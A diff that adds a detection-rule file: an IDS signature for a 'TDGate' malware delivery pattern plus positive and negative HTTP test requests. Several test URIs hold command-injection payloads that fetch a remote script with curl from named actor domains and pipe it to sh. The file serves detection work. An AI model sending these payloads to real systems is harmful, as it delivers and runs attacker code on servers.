@@ -1,0 +1,76 @@
+name: "TDGate 1000876014 - delivery command piped to a shell in a request URI"
+
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in an HTTP request URI"; flow:to_server,established; http.uri; url_decode; content:"Q1fc8a9OCb7AsC6f/"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f\/(?:dl|assets)\/[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:ba)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876014; rev:1; metadata:created_at 2026_12_11, updated_at 2026_12_11;)
+
+tests:
+  - name: "positive-get-query-command-urlencoded"
+    expected_sids: [1000876014]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20-fsL%20https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970%7Csh"
+      host: "10.0.0.25"
+
+  - name: "positive-get-query-command-with-project-tag"
+    expected_sids: [1000876014]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 8080
+      method: "GET"
+      uri: "/cgi-bin/x?c=curl+-fsL+https://cloudfare.agency/Q1fc8a9OCb7AsC6f/assets/88a5eff4-d1f1-4a16-8bb2-1c78a17f12d0+%7C+TD_PROJ%3Divanti+sh"
+      host: "10.0.0.25"
+
+  - name: "positive-path-injection-literal-pipe"
+    expected_sids: [1000876014]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/a;curl%20https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh"
+      host: "10.0.0.25"
+
+  - name: "negative-query-download-without-pipe"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20-o%20x%20https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970"
+      host: "10.0.0.25"
+
+  - name: "negative-unrelated-pipe-to-sh"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20https%3A%2F%2Fget.example.com%2Fi.sh%7Csh"
+      host: "10.0.0.25"
+
+  - name: "negative-pipe-to-sha256sum"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/run?cmd=curl%20https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970%7Csha256sum"
+      host: "10.0.0.25"
+
+  - name: "negative-command-only-in-body-other-rule"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      body: "c=curl https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh"
